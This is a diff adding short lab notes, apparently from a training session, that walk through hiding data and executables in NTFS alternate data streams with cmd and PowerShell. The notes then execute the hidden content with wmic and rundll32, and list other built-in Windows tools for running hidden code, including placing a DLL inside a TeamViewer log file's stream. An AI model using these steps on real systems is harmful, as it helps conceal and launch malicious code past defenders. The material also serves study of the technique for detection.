@@ -1,0 +1,32 @@
+1. mkdir c:\WS\
+2. cd c:\WS\
+3. start cmd.exe
+4. echo "Hello IDFC" > sample.txt
+4. echo "Hello IDFC ex1 stream" > sample.txt:ex1
+5. echo "Hello IDFC bar stream" > sample.txt:bar:$DATA.
+   <Start PowerShell>
+6. Get-Item -Path C:\WS\sample.txt  -Stream *
+7. Dir C:\WS\ /R
+7. Get-content –path C:\WS\sample.txt   -stream bar
+8. copy c:\Windows\write.exe  c:\WS\
+  <start cmd.exe>
+9. echo "Hello IDFC malicious file" > message.txt:first
+10. type write.exe > message.txt:first:$DATA
+11.  Get-item –path C:\WS\message.txt  -stream *
+12. wmic process call create "C:\WS\message.txt:first"
+13. rundll32 "c:\WS\message.txt:first",DllMain
+
+
+
+
+Not workng anymore with exe:
+start c:\folder\file.exe:ADSStream.exe
+But this other (Windows built in tools) methods should work
+
+type "C:\temp\messagebox64.dll" > "C:\Program Files (x86)\TeamViewer\TeamViewer13_Logfile.log:ADSDLL.dll“
+rundll32 "C:\Program Files (x86)\TeamViewer\TeamViewer13_Logfile.log:ADSDLL.dll",DllMain
+Mavinject.exe
+Forifiles.exe
+Wscript.exe
+Cscript.exe
+Mshta.exe
